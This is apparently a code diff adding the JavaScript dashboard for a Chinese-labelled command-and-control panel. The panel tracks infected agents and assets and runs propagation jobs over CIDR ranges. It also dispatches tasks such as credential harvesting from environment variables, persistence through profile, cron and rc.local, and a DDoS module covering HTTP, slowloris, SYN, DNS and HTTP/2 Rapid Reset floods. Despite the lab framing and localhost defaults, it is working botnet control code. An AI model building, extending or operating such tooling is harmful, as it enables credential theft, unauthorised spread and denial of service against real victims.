+function renderTasks(){let arr=[...(state.tasks||[])].sort((a,b)=>(b.created_at||0)-(a.created_at||0)||String(b.id).localeCompare(String(a.id)));const m=state.metrics?.tasks?.by_state||{};$('#badge-tasks').textContent=arr.length;$('#tasks-count').textContent=arr.length+' total';$('#ov-tasks-count').textContent='succeeded '+(m.succeeded||0)+' · failed '+(m.failed||0)+' · cancelled '+(m.cancelled||0);
+ $('#ov-tasks').innerHTML=arr.length?`<table><thead><tr><th>ID</th><th>类型</th><th>目标</th><th>状态</th><th>创建时间</th><th>结果摘要</th></tr></thead><tbody>${arr.slice(0,7).map(t=>taskRow(t,false)).join('')}</tbody></table>`:'<div class="empty">暂无任务</div>';
+ let f=arr;if(taskFilter==='succeeded')f=arr.filter(t=>t.state==='succeeded');if(taskFilter==='active')f=arr.filter(t=>['pending','assigned','running'].includes(t.state));if(taskFilter==='failed')f=arr.filter(t=>['failed','cancelled','error'].includes(t.state));
+ $('#tasks-table').innerHTML=f.length?`<table><thead><tr><th>任务 ID</th><th>类型</th><th>目标</th><th>状态</th><th>创建时间</th><th>结果摘要</th></tr></thead><tbody>${f.map(t=>taskRow(t,false)).join('')}</tbody></table>`:'<div class="empty">该筛选条件下没有任务</div>';}
+function renderJobs(){const arr=state.jobs||[];$('#badge-jobs').textContent=arr.length;const g=$('#jobs-grid');if(!arr.length){g.innerHTML='<div class="card"><div class="empty">暂无传播作业</div></div>';return}g.innerHTML=arr.map(j=>{const stats=j.stats||{};const st=Object.entries(stats).map(([k,v])=>`<span class="pill ${k==='delivered'?'green':k==='failed'||k==='error'?'red':'cyan'}">${esc(k)} · ${esc(v)}</span>`).join('')||'<span class="pill gray">no stats</span>';return `<div class="card job-card"><div class="job-top"><div><div class="job-name">${esc(j.name||j.id)}</div><div class="job-id">${esc(j.id)}</div></div><span class="state ${stateCls(j.state)}">${esc(j.state)}</span></div><div class="job-grid"><div class="job-kv"><div class="k">Mode</div><div class="v">${esc(j.mode||'—')}</div></div><div class="job-kv"><div class="k">Worker</div><div class="v">${esc(j.worker_id||j.worker||'—')}</div></div><div class="job-kv"><div class="k">CIDR</div><div class="v">${esc((j.cidrs||[]).join(', ')||'—')}</div></div><div class="job-kv"><div class="k">Ports / Protocol</div><div class="v">${esc((j.ports||[]).join(', ')||'—')} · ${esc(j.protocol||'—')}</div></div></div><div class="job-stats">${st}</div></div>`}).join('')}
+function renderStats(){const m=state.metrics||{};const ag=m.agents||{},tk=m.tasks||{},pj=m.propagation_jobs||{},as=m.assets||{};const on=ag.by_state?.online||0,total=ag.total||0,succ=tk.by_state?.succeeded||0,tt=tk.total||0,jdone=pj.by_state?.completed||0,jt=pj.total||0,aon=as.by_state?.online||0,at=as.total||0;$('#stats').innerHTML=`
+ <div class="stat"><div class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><rect x="3" y="4" width="18" height="12" rx="2"/><path d="M8 20h8M12 16v4"/></svg></div><div class="stat-label">在线 Agent</div><div class="stat-value">${on}<small> / ${total}</small></div><div class="stat-foot"><span class="pill green">● online</span>${total-on} offline</div></div>
+ <div class="stat green"><div class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M20 6 9 17l-5-5"/></svg></div><div class="stat-label">任务成功</div><div class="stat-value">${succ}<small> / ${tt}</small></div><div class="stat-foot"><span class="pill green">succeeded</span>${(tk.by_state?.failed||0)} failed</div></div>
+ <div class="stat purple"><div class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="12" cy="12" r="2.2"/><circle cx="5" cy="5" r="2"/><circle cx="19" cy="5" r="2"/><circle cx="5" cy="19" r="2"/><circle cx="19" cy="19" r="2"/><path d="m6.5 6.5 3.8 3.8M17.5 6.5l-3.8 3.8M6.5 17.5l3.8-3.8M17.5 17.5l-3.8-3.8"/></svg></div><div class="stat-label">传播作业</div><div class="stat-value">${jdone}<small> / ${jt}</small></div><div class="stat-foot"><span class="pill purple">completed</span>worker: ${esc((state.jobs||[]).map(j=>j.worker_id||j.worker).filter(Boolean)[0]||'—')}</div></div>
+ <div class="stat amber"><div class="ico"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><circle cx="12" cy="12" r="9"/><path d="M2 12h20M12 3c3 3.5 3 14 0 18M12 3c-3 3.5-3 14 0 18"/></svg></div><div class="stat-label">受感染资产</div><div class="stat-value">${aon}<small> / ${at}</small></div><div class="stat-foot"><span class="pill amber">online assets</span>findings ${m.findings?.total||0}</div></div>`}
+const LOGMAP={'gateway: agent registered':['Agent 注册上线','green'],'gateway: agent disconnected':['Agent 断开连接','amber'],'gateway: tls handshake failed':['TLS 握手失败','red'],'c2 services started':['C2 服务已启动','cyan'],'C2 lab policy enabled':['实验室策略已加载','gray'],'artifact store enabled':['制品库已启用','gray'],'gateway: heartbeat':['心跳','green']};
+function renderActivity(){const logs=state.logs||[];const el=$('#activity');if(!logs.length){el.innerHTML='<div class="empty">暂无日志</div>';return}el.innerHTML=logs.slice(0,40).map(l=>{let title=l.msg,cls='gray';if(LOGMAP[l.msg]){[title,cls]=LOGMAP[l.msg]}else if(/error|fail/i.test(l.level||''))cls='red';else if(/registered|started/i.test(l.msg||''))cls='green';else if(/disconnect/i.test(l.msg||''))cls='amber';const t=(l.time||'').slice(11,19)||'--:--:--';const extra=[l.agent_id?'agent='+l.agent_id:'',l.arch?l.arch:'',l.version?'v'+l.version:'',l.remote||'',l.err||''].filter(Boolean).join(' · ');return `<div class="log-item"><div class="log-dot ${cls}"></div><div class="log-main"><div class="log-msg">${esc(title)} ${l.agent_id?`<b>${esc(l.agent_id)}</b>`:''}</div>${extra?`<div class="log-meta">${esc(extra)}</div>`:''}</div><div class="log-time">${esc(t)}</div></div>`}).join('')}
+function renderConsoleAgents(){const sel=$('#f-agent');const cur=sel.value;const arr=(state?.agents||[]).filter(a=>a.online||a.state==='online');if(!arr.length){sel.innerHTML='<option value="">— 无在线 Agent —</option>';return}sel.innerHTML=arr.map(a=>`<option value="${esc(a.agent_id)}">${esc(a.agent_id)} · ${esc(a.os)}/${esc(a.arch)} · online</option>`).join('');if(cur&&arr.some(a=>a.agent_id===cur))sel.value=cur}
+function isOnlineAgent(a){return !!(a&&(a.online||a.state==='online'))}
+function isFailedTask(t){const s=String((t&&t.state)||'').toLowerCase();return s==='failed'||s==='error'}
+function fmtClockLocal(ms){const d=new Date(ms);return `${pad(d.getHours())}:${pad(d.getMinutes())}:${pad(d.getSeconds())}`}
+function c2Health(c2){
+ if(!c2)return {tone:'unknown',token:'UNKNOWN'};
+ const raw=String(c2.status||'unknown').toLowerCase();
+ if(raw==='ok')return {tone:'ok',token:'ONLINE'};
+ if(Number(c2.healthHttp)>0||c2.apiReachable===true)return {tone:'warn',token:'DEGRADED'};
+ if(raw==='unknown'||raw==='')return {tone:'unknown',token:'UNKNOWN'};
+ return {tone:'bad',token:'OFFLINE'};
+}
+function updateHealth(){
+ const stale=connectionState==='reconnecting'&&!!state;
+ const h=state?c2Health(state.c2):{tone:'unknown',token:'UNKNOWN'};
+ const hc=$('#health-c2');hc.dataset.tone=h.tone;hc.classList.toggle('stale',stale);$('#health-c2-val').textContent=h.token;
+ const w=state&&state.worker?state.worker:null;const wr=!!(w&&w.running);
+ const hw=$('#health-worker');hw.dataset.tone=state?(wr?'ok':'warn'):'unknown';hw.classList.toggle('stale',stale);$('#health-worker-val').textContent=state?(wr?'ONLINE':'OFFLINE'):'UNKNOWN';
+ const arr=(state&&state.agents)||[];const on=arr.filter(isOnlineAgent).length,total=arr.length;
+ const ha=$('#health-agents');ha.dataset.tone=!state?'unknown':(total===0?'unknown':(on===total?'ok':(on===0?'bad':'warn')));ha.classList.toggle('stale',stale);$('#health-agents-val').textContent=state?`${on} / ${total}`:'–';
+ const failed=((state&&state.tasks)||[]).filter(isFailedTask).length;
+ const hf=$('#health-failed');hf.dataset.tone=!state?'unknown':(failed>0?'warn':'ok');hf.classList.toggle('stale',stale);$('#health-failed-val').textContent=state?String(failed):'–';
+}
+function updateFreshness(){
+ const box=$('#freshness'),st=$('#fresh-state'),last=$('#fresh-last'),tm=$('#fresh-time'),mode=$('#fresh-mode');
+ const rec=connectionState==='reconnecting';
+ box.classList.toggle('reconnecting',rec);
+ mode.hidden=false;
+ if(connectionState==='online'&&lastSuccessAt){st.hidden=true;st.textContent='';last.hidden=false;tm.textContent=fmtClockLocal(lastSuccessAt);}
+ else if(rec){st.hidden=false;st.textContent='重连中';last.hidden=!lastSuccessAt;if(lastSuccessAt)tm.textContent=fmtClockLocal(lastSuccessAt);}
+ else {st.hidden=false;st.textContent='等待首次更新…';last.hidden=true;}
+}
+function updateConnectionUI(){
+ const pill=$('#c2-status'),txt=$('#c2-status-text');
+ pill.classList.remove('off','warn');
+ let token='CONNECTING',cls='';
+ if(connectionState==='reconnecting'){token='RECONNECTING';cls='warn';}
+ else if(connectionState==='online'&&state&&state.c2){const h=c2Health(state.c2);token='C2 '+h.token;cls=h.tone==='ok'?'':(h.tone==='bad'?'off':'warn');}
+ txt.textContent=token;if(cls)pill.classList.add(cls);
+ updateHealth();updateFreshness();
+}
+function render(){if(!state)return;renderStats();renderAgents();renderTasks();renderJobs();renderActivity();renderConsoleAgents();updateConnectionUI()}
+async function refresh(manual){
+ if(pollInFlight)return;
+ pollInFlight=true;
+ const ctl=new AbortController();const timer=setTimeout(()=>ctl.abort(),15000);
+ try{
+  const r=await fetch('/api/overview',{cache:'no-store',signal:ctl.signal});
+  if(!r.ok)throw new Error('HTTP '+r.status);
+  const next=await r.json();
+  if(!next||typeof next!=='object'||!next.c2)throw new Error('invalid overview response');
+  state=next;lastSuccessAt=Date.now();pollFailures=0;connectionState='online';render();
+  if(manual)toast('数据已刷新');
+ }catch(e){
+  pollFailures++;connectionState='reconnecting';updateConnectionUI();
+  const msg=(e&&e.name==='AbortError')?'timeout':String(e&&e.message||e);
+  if(manual||pollFailures===1)toast('刷新失败: '+msg,true);
+ }finally{clearTimeout(timer);pollInFlight=false;}
+}
+async function sendTask(type,selector,payload){const out=$('#console-out');const t0=performance.now();try{const r=await fetch('/api/task',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({type,target_selector:selector,payload:payload||{}})});const j=await r.json();const ms=Math.round(performance.now()-t0);if(r.ok){toast(`已下发 ${type} → ${selector}`);if(out){out.innerHTML=`<span class="ok">✓ HTTP ${r.status} · ${ms}ms</span>\n<span class="key">task_id</span> ${esc(j.id||'')}\n<span class="key">state</span>   ${esc(j.state||'')}\n\n${esc(JSON.stringify(j,null,2))}`}}else{toast('下发失败: '+(j.error?.message||j.error||'unknown'),true);if(out)out.innerHTML=`<span class="err">✗ HTTP ${r.status}</span>\n${esc(JSON.stringify(j,null,2))}`}setTimeout(()=>refresh(false),700)}catch(e){toast('请求失败: '+e.message,true)}}
+function showTask(id){const t=(state.tasks||[]).find(x=>x.id===id);if(!t)return;$('#modal-title').textContent='任务详情 · '+t.type;const payload=JSON.stringify({id:t.id,type:t.type,state:t.state,target_selector:t.target_selector,priority:t.priority,created_by:t.created_by,created_at:fmtUnix(t.created_at),updated_at:fmtUnix(t.updated_at),attempts:t.attempts,result:t.result,error_code:t.error_code},null,2);$('#modal-body').innerHTML=`<div class="kvline"><span><b>状态</b><span class="state ${stateCls(t.state)}">${esc(t.state)}</span></span><span><b>目标</b>${esc(t.target_selector||'—')}</span><span><b>尝试</b>${esc(t.attempts)}</span><span><b>创建</b>${esc(fmtUnix(t.created_at))}</span></div><pre>${esc(payload)}</pre>`;$('#modal').classList.add('show')}
+document.addEventListener('click',async e=>{const b=e.target.closest('[data-act]');if(b){e.stopPropagation();const act=b.dataset.act,ag=b.dataset.agent;b.disabled=true;const old=b.textContent;b.textContent='…';await sendTask(act,ag,{});setTimeout(()=>{b.disabled=false;b.textContent=old},900);return}const row=e.target.closest('tr[data-task]');if(row){showTask(row.dataset.task);return}const tab=e.target.closest('.tab');if(tab){taskFilter=tab.dataset.filter;$$('.tab').forEach(x=>x.classList.toggle('active',x===tab));renderTasks()}});
+$('#modal-x').onclick=()=>$('#modal').classList.remove('show');$('#modal').onclick=e=>{if(e.target.id==='modal')$('#modal').classList.remove('show')};document.addEventListener('keydown',e=>{if(e.key==='Escape')$('#modal').classList.remove('show')});
+$('#refresh-btn').onclick=()=>refresh(true);
+$('#f-type').onchange=e=>{$('#f-custom-wrap').style.display=e.target.value==='custom'?'block':'none'};
+$$('.tpl').forEach(b=>b.onclick=()=>{const k=b.dataset.tpl;const type=$('#f-type');if(k==='ping'){type.value='ping';$('#f-payload').value='{}'}else if(k==='persist_status'){type.value='persist_status';$('#f-payload').value=JSON.stringify({methods:['profile','xdg','cron','rclocal'],name:'atomic-lab-agent'},null,0)}else if(k==='harvest'){type.value='harvest_credentials';$('#f-payload').value=JSON.stringify({include_env:true,max_total_bytes:65536},null,0)}else if(k==='clear'){$('#f-payload').value='{}'}type.dispatchEvent(new Event('change'))});
+$('#send-task').onclick=async()=>{let type=$('#f-type').value;if(type==='custom')type=$('#f-custom').value.trim();const sel=$('#f-agent').value;if(!type||!sel){toast('请选择在线 Agent 并填写任务类型',true);return}let payload={};const raw=$('#f-payload').value.trim();if(raw){try{payload=JSON.parse(raw)}catch(err){toast('Payload 不是合法 JSON: '+err.message,true);return}}$('#send-task').disabled=true;await sendTask(type,sel,payload);$('#send-task').disabled=false};
+$('#clear-out').onclick=()=>{$('#console-out').innerHTML='<span class="dim">// 等待下发任务…</span>'};
+function tick(){const d=new Date();$('#clock-date').textContent=`${d.getFullYear()}-${pad(d.getMonth()+1)}-${pad(d.getDate())} ${pad(d.getHours())}:${pad(d.getMinutes())}:${pad(d.getSeconds())}`}
+tick();setInterval(tick,1000);refresh(false);setInterval(()=>refresh(false),3000);
+/* ================= Attack / Propagation extensions ================= */
+TITLES.attack=['攻击 / 压测 Attack','Agent 内置 DDoS / 压力测试向量 · 仅隔离靶场'];
+let watchAttackTaskId=null;
+const VECDESC={
+ http:'HTTP/1.1 请求洪泛：目标填完整 URL（如 http://127.0.0.1:8080/），支持 method / randomize / payload_size（body 大小）与 CacheBust。',
+ slowloris:'慢速头部：每个连接每 3 秒补一行头，占住服务端 worker。目标为 IP:PORT。',
+ slowpost:'RUDY 慢速 POST：声明 1 GiB Content-Length，每 2 秒滴灌 payload_size 字节（1–256）。',
+ tcp:'TCP 数据洪泛：建立连接后写入随机数据，真实源地址，纯 Go 无需 raw；可开启 TCP Stream 长连接持续发送。',
+ udp:'UDP 随机载荷洪泛：payload_size 为每包字节数（默认 512）。',
+ syn:'TCP SYN 洪泛：Linux raw socket 发 40 字节 SYN，不完成握手，需 root/CAP_NET_RAW，仅 IPv4。',
+ dnsq:'DNS 随机查询洪泛：向目标 UDP 53 发送随机 QNAME 的 A 查询；可附加固定后缀、随机标签数与 EDNS0。',
+ slowread:'SlowRead：发送 HTTP/1.1 GET 后读取响应头，以极小速率读取或完全不读 body，长期占用连接。目标仅支持 http:// URL。',
+ 'slowpost-chunked':'分块慢速 POST：发送 Transfer-Encoding: chunked 的 POST 头并声明超大分块，按 slow_post_interval_ms 滴灌 payload_size 字节（0→1，最大 256）且永不结束分块。目标填 IP:PORT。',
+ http2:'HTTP/2 请求洪泛：对 URL 目标使用 h2c-prior（http://）或 tls-alpn（https://）；支持 method / randomize / payload_size（body 大小）。',
+ 'h2-rapid-reset':'HTTP/2 Rapid Reset：快速打开流，发送 HEADERS 后立即以 RST_STREAM(CANCEL) 重置；支持 h2c-prior 或 tls-alpn。',
+ 'h2-continuation':'HTTP/2 CONTINUATION：发送不完整 HEADERS 后持续发送 CONTINUATION 帧；h2_continuation_frames 与 h2_frame_bytes 仅此向量可用。',
+ 'h2-settings':'HTTP/2 SETTINGS：在连接上持续发送空 SETTINGS 帧；支持 h2c-prior 或 tls-alpn，无额外数值字段。',
+ 'h2-ping':'HTTP/2 PING：持续发送带 8 字节序列载荷的 PING 帧；支持 h2c-prior 或 tls-alpn，无额外数值字段。',
+ 'h2-empty-data':'HTTP/2 Empty DATA：打开流后持续发送零长度 DATA 帧；支持 h2c-prior 或 tls-alpn，无额外数值字段。',
+ 'tls-handshake':'TLS 握手：对目标 IP:PORT 新建 TLS 连接；full 完成握手，clienthello 仅发送 ClientHello 后关闭。始终校验证书，可配置 SNI、ALPN、追加 CA。',
+ ack:'TCP ACK 原始包：Linux raw IPv4 socket 发送独立 ACK 段（真实源地址，无伪造；随机端口/序列号/确认号），需 root/CAP_NET_RAW；仅 IPv4，无额外字段，忽略 payload_size。',
+ teamspeak:'TeamSpeak 3 状态查询 UDP 包；payload_size 填 0 使用固定报文；可选校验响应。',
+ raknet:'RakNet Unconnected Ping（Minecraft/游戏服常用）；payload_size 填 0。',
+ 'raknet-handshake':'RakNet OpenConnectionRequest1 实验向量；payload_size 填 0。',
+ openvpn:'OpenVPN HardReset 包；payload_size 填 0。',
+ vse:'Valve Source Engine A2S_INFO 查询（CS/求生之路等）；payload_size 填 0。'
+};
+const PROTO_VECS=['teamspeak','raknet','raknet-handshake','openvpn','vse'];
+const H2_FRAME_VECS=['h2-rapid-reset','h2-continuation','h2-settings','h2-ping','h2-empty-data'];
+const H2_VECS=new Set(['http2',...H2_FRAME_VECS]);
+const URL_VECS=new Set(['http','slowread',...H2_VECS]);
+const ZERO_SIZE_VECS=new Set([...PROTO_VECS,'slowread','tls-handshake','ack',...H2_FRAME_VECS]);
+const ATK_TARGET_DEFAULTS={http:'http://127.0.0.1:8080/',slowread:'http://127.0.0.1:8080/',slowloris:'127.0.0.1:8080',slowpost:'127.0.0.1:8080','slowpost-chunked':'127.0.0.1:8080',tcp:'127.0.0.1:22',udp:'127.0.0.1:53',dnsq:'127.0.0.1:53',syn:'127.0.0.1:80',ack:'127.0.0.1:80','tls-handshake':'127.0.0.1:443',teamspeak:'127.0.0.1:9987',raknet:'127.0.0.1:19132','raknet-handshake':'127.0.0.1:19132',openvpn:'127.0.0.1:1194',vse:'127.0.0.1:27015'};
+const H2_DEFAULT_HTTP='http://127.0.0.1:8080/';
+const H2_DEFAULT_HTTPS='https://127.0.0.1:8443/';
+function csvList(v){return String(v||'').split(/[\s,]+/).map(s=>s.trim()).filter(Boolean)}
+function urlList(v){return String(v||'').split(/[\n,]+/).map(s=>s.trim()).filter(Boolean)}
+function fillAttackAgents(){const sel=$('#atk-agent');const cur=sel.value;const arr=(state?.agents||[]).filter(a=>a.online||a.state==='online');if(!arr.length){sel.innerHTML='<option value="">— 无在线 Agent —</option>';return}sel.innerHTML=arr.map(a=>`<option value="${esc(a.agent_id)}">${esc(a.agent_id)} · ${esc(a.os)}/${esc(a.arch)} · online</option>`).join('');if(cur&&arr.some(a=>a.agent_id===cur))sel.value=cur}
+function renderWorker(){const w=(state&&state.worker)||{};const st=$('#worker-state');st.className='state '+(w.running?'online':'offline');st.textContent=w.running?'ONLINE':'OFFLINE';$('#worker-pid-val').textContent=w.pid||'—';$('#worker-id-val').textContent=w.worker_id||'worker-1';$('#worker-cidr-val').textContent=w.allowed_cidrs||'127.0.0.1/32';const art=(w.artifact||'—').split('/').pop();$('#worker-art-val').textContent=art;$('#worker-art-val').title=w.artifact||'';$('#worker-log').textContent=(w.log&&w.log.trim())?w.log:'// worker.log 暂无输出';$('#worker-log').scrollTop=$('#worker-log').scrollHeight}
+function renderAttackTasks(){const arr=[...(state.tasks||[])].filter(t=>t.type==='attack').sort((a,b)=>(b.created_at||0)-(a.created_at||0));const el=$('#attack-tasks');if(!arr.length){el.innerHTML='<div class="empty">暂无压测任务</div>'}else{el.innerHTML=`<table><thead><tr><th>ID</th><th>Agent</th><th>向量</th><th>状态</th><th>Attempts / Sent / Errors</th><th>耗时</th></tr></thead><tbody>${arr.map(t=>{const st=t.result&&t.result.stats||null;return `<tr data-task="${esc(t.id)}" style="cursor:pointer"><td class="mono">${esc(String(t.id).slice(0,8))}</td><td class="mono muted">${esc(t.target_selector||'')}</td><td><span class="pill amber">${esc(st?.vector||'attack')}</span></td><td><span class="state ${stateCls(t.state)}">${esc(t.state)}</span></td><td class="mono muted">${st?`${esc(st.attempts)} / ${esc(st.sent)} / ${esc(st.errors)}`:(t.error_code?esc(t.error_code):'—')}</td><td class="mono muted">${st?(esc(st.duration_ms)+' ms'):'—'}</td></tr>`}).join('')}</tbody></table>`}
+ if(watchAttackTaskId){const t=arr.find(x=>x.id===watchAttackTaskId);if(t&&['succeeded','failed','cancelled','error'].includes(t.state)){const out=$('#attack-out');const ok=t.state==='succeeded';out.innerHTML=`<span class="${ok?'ok':'err'}">${ok?'✓':'✗'} 任务 ${esc(t.state)} · ${esc(t.type)}</span>\n<span class="key">task_id</span> ${esc(t.id)}\n<span class="key">agent</span>   ${esc(t.target_selector)}\n\n${esc(JSON.stringify(t.result??{error:t.error_code},null,2))}`;watchAttackTaskId=null}}}
+function renderAttack(){renderWorker();fillAttackAgents();renderAttackTasks()}
+const __baseRender=render;render=function(){__baseRender();renderAttack()};
+function syncAttackFields(){
+ const vector=$('#atk-vector').value;
+ $$('#view-attack [data-vectors]').forEach(el=>{el.hidden=!el.dataset.vectors.split(/\s+/).includes(vector)});
+ const h2=H2_VECS.has(vector),h2mode=$('#atk-h2-mode').value;
+ $$('#view-attack [data-h2-cont]').forEach(el=>{el.hidden=!h2||vector!=='h2-continuation'});
+ $$('#view-attack [data-h2-tls]').forEach(el=>{el.hidden=!h2||h2mode!=='tls-alpn'});
+ const cb=$('#atk-cachebust').value;
+ $('#atk-cachebust-param').disabled=cb!=='query';
+ $('#atk-cachebust-bytes').disabled=cb==='';
+ $('#atk-edns-size').disabled=!$('#atk-edns0').checked;
+ $('#atk-tcp-interval').disabled=!$('#atk-tcp-stream').checked;
+}
+function targetSuggestions(){return Object.values(ATK_TARGET_DEFAULTS).concat([H2_DEFAULT_HTTP,H2_DEFAULT_HTTPS])}
+function suggestedTarget(vector){if(H2_VECS.has(vector))return $('#atk-h2-mode').value==='tls-alpn'?H2_DEFAULT_HTTPS:H2_DEFAULT_HTTP;return ATK_TARGET_DEFAULTS[vector]||''}
+function maybeSuggestTarget(vector){const t=$('#atk-target'),cur=t.value.trim();if(!cur||targetSuggestions().includes(cur)){const s=suggestedTarget(vector);if(s)t.value=s}}
+function syncH2Mode(){const vector=$('#atk-vector').value;if(!H2_VECS.has(vector))return;maybeSuggestTarget(vector);syncAttackFields()}
+function describeVector(){const v=$('#atk-vector').value;maybeSuggestTarget(v);const d=$('#vec-desc');d.innerHTML=esc(VECDESC[v]||'');syncAttackFields()}
+function attackNum(id){return Number($(id).value)}
+function validateAttackOptions(vector,targets){
+ if(vector==='slowread'&&targets.some(t=>!/^http:\/\//i.test(t))){toast('slowread 仅支持 http:// URL',true);return false}
+ if(vector==='slowpost'){const size=attackNum('#atk-size');if(!Number.isFinite(size)||size<1||size>256){toast('slowpost 的 payload_size 必须在 1–256',true);return false}}
+ if(vector==='http'){
+  const mode=$('#atk-cachebust').value;
+  if(mode){
+   let bytes=attackNum('#atk-cachebust-bytes');if(!Number.isFinite(bytes)||bytes===0)bytes=8;
+   if(bytes<4||bytes>32){toast('CacheBust 随机字节数必须在 4–32',true);return false}
+   if(mode==='query'){const p=$('#atk-cachebust-param').value.trim()||'_cb';if(!/^[A-Za-z0-9_.-]{1,32}$/.test(p)){toast('CacheBust 参数名仅允许字母、数字、_ . -，长度 1–32',true);return false}}
+  }
+ }
+ if(vector==='dnsq'){
+  const labels=attackNum('#atk-dns-labels');if(!Number.isInteger(labels)||labels<0||labels>3){toast('DNS 随机标签数必须为 0–3 的整数',true);return false}
+  if($('#atk-edns0').checked){let sz=attackNum('#atk-edns-size');if(!Number.isFinite(sz)||sz===0)sz=1232;if(sz<512||sz>1232){toast('EDNS UDP 大小必须在 512–1232',true);return false}}
+ }
+ if(vector==='tcp'&&$('#atk-tcp-stream').checked){
+  let iv=attackNum('#atk-tcp-interval');if(!Number.isFinite(iv))iv=0;if(iv!==0&&(iv<50||iv>60000)){toast('TCP Stream 间隔必须为 0 或 50–60000 ms',true);return false}
+ }
+ if(vector==='tls-handshake'){
+  const alpn=$('#atk-tls-alpn').value.split(',').map(s=>s.trim()).filter(Boolean);
+  if(alpn.length>8){toast('TLS ALPN 最多填写 8 项',true);return false}
+  if(alpn.some(p=>p.length>255||/[^\x20-\x7e]/.test(p))){toast('TLS ALPN 每项须为 1–255 个可打印 ASCII 字符',true);return false}
+ }
+ if(vector==='slowread'){
+  const bytes=attackNum('#atk-slowread-bytes');if(!Number.isInteger(bytes)||bytes<0||bytes>256){toast('SlowRead 每次读取字节必须为 0–256 的整数',true);return false}
+  let iv=attackNum('#atk-slowread-interval');if(!Number.isFinite(iv))iv=0;if(iv!==0&&(iv<100||iv>60000)){toast('SlowRead 读取间隔必须为 0 或 100–60000 ms',true);return false}
+  const rb=attackNum('#atk-slowread-recvbuf');if(!Number.isFinite(rb)||(rb!==0&&(rb<1024||rb>4194304))){toast('SlowRead SO_RCVBUF 必须为 0 或 1024–4194304',true);return false}
+ }
+ if(vector==='slowpost-chunked'){
+  const size=attackNum('#atk-size');if(!Number.isFinite(size)||!Number.isInteger(size)||size<0||size>256){toast('slowpost-chunked 的 payload_size 必须在 0–256',true);return false}
+  let iv=attackNum('#atk-slowpost-interval');if(!Number.isFinite(iv))iv=0;if(!Number.isInteger(iv)){toast('slow_post_interval_ms 必须为整数毫秒',true);return false}if(iv!==0&&(iv<100||iv>60000)){toast('slow_post_interval_ms 必须为 0 或 100–60000',true);return false}
+ }
+ if(H2_VECS.has(vector)){
+  const mode=$('#atk-h2-mode').value;
+  if(mode!=='h2c-prior'&&mode!=='tls-alpn'){toast('HTTP/2 模式无效',true);return false}
+  if(targets.some(t=>!/^https?:\/\//i.test(t))){toast('HTTP/2 目标必须为 http:// 或 https:// URL',true);return false}
+  if(mode==='tls-alpn'&&targets.some(t=>!/^https:\/\//i.test(t))){toast('HTTP/2 tls-alpn 仅支持 https:// URL',true);return false}
+  if(mode==='h2c-prior'&&targets.some(t=>!/^http:\/\//i.test(t))){toast('HTTP/2 h2c-prior 仅支持 http:// URL',true);return false}
+  if(vector==='http2'){const size=attackNum('#atk-size');if(!Number.isFinite(size)||!Number.isInteger(size)||size<0||size>1048576){toast('http2 的 payload_size 必须在 0–1048576',true);return false}}
+  if(vector==='h2-continuation'){
+   let n=attackNum('#atk-h2-cont-frames'),b=attackNum('#atk-h2-frame-bytes');if(!Number.isFinite(n))n=0;if(!Number.isFinite(b))b=0;
+   if(!Number.isInteger(n)||!Number.isInteger(b)){toast('HTTP/2 CONTINUATION 帧数与每帧字节必须为整数',true);return false}
+   const fn=n===0?16:n,fb=b===0?1024:b;
+   if(fn<1||fn>128){toast('h2_continuation_frames 必须在 1–128',true);return false}
+   if(fb<1||fb>16384){toast('h2_frame_bytes 必须在 1–16384',true);return false}
+   if(fn*fb>65472){toast('HTTP/2 CONTINUATION 头块超过 65472 字节预算',true);return false}
+  }
+  if(mode==='tls-alpn'){
+   const sni=$('#atk-h2-sni').value.trim();
+   if(sni&&(sni.length>253||/[^\x21-\x7e]|[\/\\]/.test(sni))){toast('HTTP/2 SNI 须为 1–253 个可打印 ASCII 字符，不能含空白、斜杠或反斜杠',true);return false}
+  }
+ }
+ if(vector==='ack'){
+  const re=/^(?:(?:25[0-5]|2[0-4]\d|1\d\d|[1-9]?\d)\.){3}(?:25[0-5]|2[0-4]\d|1\d\d|[1-9]?\d):(\d{1,5})$/;
+  const ok=targets.every(t=>{const m=re.exec(t);return !!m&&Number(m[1])>=1&&Number(m[1])<=65535});
+  if(!ok){toast('ack 目标必须为 IPv4:PORT',true);return false}
+ }
+ return true;
+}
+function buildAttackPayload(targets,size){
+ const vector=$('#atk-vector').value,n=attackNum;
+ const payload={vector,targets,allowed_cidrs:csvList($('#atk-cidrs').value),protected_ips:csvList($('#atk-protected').value),concurrency:n('#atk-conc'),duration_sec:n('#atk-duration'),max_requests:n('#atk-maxreq'),payload_size:size,method:$('#atk-method').value.toUpperCase(),randomize:$('#atk-randomize').checked,rate:n('#atk-rate'),timeout_ms:n('#atk-timeout')};
+ if(URL_VECS.has(vector))payload.urls=targets;
+ if(vector==='http'){
+  const mode=$('#atk-cachebust').value||'';payload.cache_bust=mode;
+  if(mode){
+   let bytes=n('#atk-cachebust-bytes');if(!Number.isFinite(bytes)||bytes===0)bytes=8;payload.cache_bust_bytes=bytes;
+   if(mode==='query')payload.cache_bust_param=$('#atk-cachebust-param').value.trim()||'_cb';
+  }
+ }
+ if(vector==='dnsq'){
+  payload.dns_suffix=$('#atk-dns-suffix').value.trim();payload.dns_random_labels=n('#atk-dns-labels');
+  const edns=$('#atk-edns0').checked;payload.edns0=edns;
+  let sz=edns?n('#atk-edns-size'):0;if(edns&&(!Number.isFinite(sz)||sz===0))sz=1232;payload.edns_udp_size=sz;
+ }
+ if(vector==='tcp'){
+  const stream=$('#atk-tcp-stream').checked;payload.tcp_stream=stream;
+  let iv=stream?n('#atk-tcp-interval'):0;if(stream&&!Number.isFinite(iv))iv=0;payload.tcp_stream_interval_ms=iv;
+ }
+ if(vector==='slowread'){
+  payload.slow_read_bytes=n('#atk-slowread-bytes');
+  let iv=n('#atk-slowread-interval');if(!Number.isFinite(iv))iv=0;payload.slow_read_interval_ms=iv;
+  payload.slow_read_recv_buf=n('#atk-slowread-recvbuf');
+ }
+ if(vector==='tls-handshake'){
+  payload.tls_handshake_mode=$('#atk-tls-mode').value;
+  payload.tls_server_name=$('#atk-tls-sni').value.trim();
+  payload.tls_alpn=$('#atk-tls-alpn').value.split(',').map(s=>s.trim()).filter(Boolean);
+  payload.tls_ca_file=$('#atk-tls-ca').value.trim();
+ }
